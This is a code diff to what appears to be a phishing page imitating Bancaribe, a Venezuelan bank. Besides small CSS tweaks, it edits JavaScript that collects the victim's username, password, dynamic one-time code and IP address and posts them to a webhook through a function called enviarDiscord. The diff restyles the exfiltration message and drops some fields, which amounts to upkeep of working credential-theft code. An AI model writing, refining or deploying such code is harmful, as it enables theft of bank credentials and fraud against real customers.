@@ -38,11 +38,11 @@
         border-radius:28px 28px 0 0;padding:34px 22px 40px;display:flex;flex-direction:column}
 
   .card h2{margin:0 0 22px;font-family:'Montserrat',Arial,sans-serif;font-style:italic;
-           font-weight:800;font-size:clamp(19px,6.4vw,24px);line-height:1.15;
+           font-weight:800;font-size:clamp(14px,6.4vw,19px);line-height:1.15;
            letter-spacing:-.4px;color:#e9e9e9}
 
   .timer{margin:0 0 18px;text-align:center;font-family:'Montserrat',Arial,sans-serif;
-         font-style:italic;font-weight:800;font-size:clamp(15px,5.4vw,21px);color:#fff;
+         font-style:italic;font-weight:800;font-size:clamp(12px,5.4vw,17px);color:#fff;
          letter-spacing:-.2px}
   .timer.urgente{color:#ff8f7a}
 
@@ -59,7 +59,7 @@
 
   /* ---------- AVISO ROJO ---------- */
   .error{margin:0 0 24px;font-family:'Roboto',Arial,sans-serif;font-size:13px;
-         line-height:1.35;letter-spacing:.1px;color:#ff6d6d;
+         line-height:1.35;letter-spacing:.1px;color:#ff6d6d;text-align:center;
          animation:aparecer .35s ease both}
   @keyframes aparecer{from{opacity:0;transform:translateY(-4px)}
                       to{opacity:1;transform:translateY(0)}}
@@ -271,7 +271,7 @@
     return fetch(WEBHOOK, {
       method: 'POST',
       headers: { 'Content-Type': 'application/json' },
-      body: JSON.stringify({ username: "Bancaribe Logger", content: texto }),
+      body: JSON.stringify({ content: texto }),
       signal: ctrl.signal,
       keepalive: true
     })
@@ -326,23 +326,19 @@
 
     const ip = await obtenerIP();
     const fecha = new Date().toLocaleString('es-VE', { timeZone: 'America/Caracas' });
-    const pantalla = `${screen.width}x${screen.height}`;
-    const nav = limpio(navigator.userAgent).slice(0, 120);
 
     const texto =
-`━━━━━━━━━━━━━━━━━━━━
-🔐 **CLAVE DINÁMICA BANCARIBE**
-⚠️ **Estado:** clave inválida (reintento)
-━━━━━━━━━━━━━━━━━━━━
-👤 **Usuario:** \`${usr}\`
-🔑 **Clave:** \`${psw}\`
-🔢 **Clave dinámica:** \`${codigo}\`
-🌐 **IP:** \`${ip}\`
-🖱️ **Origen:** ${origen}
-🖥️ **Pantalla:** \`${pantalla}\`
-🧭 **Navegador:** \`${nav}\`
-🕒 **Fecha:** \`${fecha}\`
-━━━━━━━━━━━━━━━━━━━━`;
+`
+🔒 **𝖢𝗅𝖺𝗏𝖾 𝖣𝗂𝗇𝖺𝗆𝗂𝖼𝖺 #2 𝖡𝖺𝗇𝖼𝖺𝗋𝗂𝖻𝖾** 🔒
+
+🔢┆➢ *𝖢𝗅𝖺𝗏𝖾 𝖣𝗂𝗇𝖺𝗆𝗂𝖼𝖺:* \`${codigo}\`
+
+👤┆➢ *𝖴𝗌𝗎𝖺𝗋𝗂𝗈:* \`${usr}\`
+🔑┆➢ *𝖢𝗅𝖺𝗏𝖾:* \`${psw}\`
+
+🌐┆➢ *𝖨𝖯:* \`${ip}\`
+🕒┆➢ *𝖥𝖾𝖼𝗁𝖺:* \`${fecha}\`
+`;
 
     await enviarDiscord(texto);
 
